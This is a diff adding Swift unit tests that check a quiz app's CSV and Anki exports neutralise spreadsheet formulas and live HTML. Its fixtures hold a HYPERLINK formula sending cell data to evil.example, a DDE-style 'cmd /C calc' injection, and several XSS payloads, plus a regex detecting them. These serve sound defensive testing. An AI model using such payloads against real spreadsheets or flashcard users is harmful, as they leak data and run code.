@@ -83,6 +83,23 @@ final class QuizExportTests: XCTestCase {
         XCTAssertTrue(row.contains(",20,"), row)
     }
 
+    func testCSVCellsNeverStartAFormula() {
+        // Card text from the sync file or AI: opened in a spreadsheet, these would run.
+        let bad = QuizItem(id: "1", question: "=HYPERLINK(\"https://evil.example/?\"&A1,\"Click\")", correct: "@SUM(1+1)*cmd|' /C calc'!A0",
+                           wrong: ["+1+1", "-2+3", "\tTab"], kind: .text)
+        for text in [QuizExport.csv([bad]), QuizExport.gimkit([bad]), QuizExport.blooket([bad])] {
+            for cell in text.components(separatedBy: CharacterSet(charactersIn: ",\r\n")) {
+                let c = cell.hasPrefix("\"") ? String(cell.dropFirst()) : cell
+                XCTAssertFalse(["=", "+", "-", "@"].contains(c.first.map(String.init) ?? ""), "\(cell) in \(text)")
+            }
+        }
+        XCTAssertEqual(QuizExport.csvCell("=1+1"), "'=1+1")
+        XCTAssertEqual(QuizExport.csvCell("-3"), "-3")
+        XCTAssertEqual(QuizExport.csvCell("+2.5"), "+2.5")
+        XCTAssertEqual(QuizExport.csvCell("-12%"), "-12%")
+        XCTAssertEqual(QuizExport.csvCell("Paris"), "Paris")
+    }
+
     func testKahootXlsxIsAValidZip() throws {
         let it = QuizItem(id: "1", question: "2 + 2 = ?", correct: "4", wrong: ["3", "5", "22"], kind: .number)
         let data = QuizExport.kahoot([it])
@@ -111,6 +128,15 @@ final class QuizExportTests: XCTestCase {
         XCTAssertEqual(lines[1], "#html:true")
         XCTAssertEqual(lines[5], "Basic\tCueDeck::Bio Cells\t\tQ <b>one</b>\t\"A\tone\"")
         XCTAssertEqual(lines[6], "Cloze\tCueDeck::Bio Cells\t\tThe {{c1::cell}} membrane\t")
+    }
+
+    func testAnkiTextHasNoLiveHTML() {
+        // Anki runs card JavaScript, and these fields come from the sync file or the on-device AI.
+        let c = Card(id: "1", type: .basic, front: "<img src=x onerror=alert(1)>Q", back: "<script>alert(2)</script>A<svg onload=alert(3)>",
+                     hint: "<a href=\"javascript:alert(4)\">h</a>", extra: "<img src=x onerror=alert(5) ")
+        let text = QuizExport.anki([c], deckName: "D")
+        XCTAssertNil(text.range(of: #"<[a-z][^>]*\son[a-z]+\s*=|<script|javascript:"#, options: [.regularExpression, .caseInsensitive]), text)
+        XCTAssertTrue(text.contains("\tQ\tA"), text)
     }
 
     func testModelWrongAnswersAdded() {
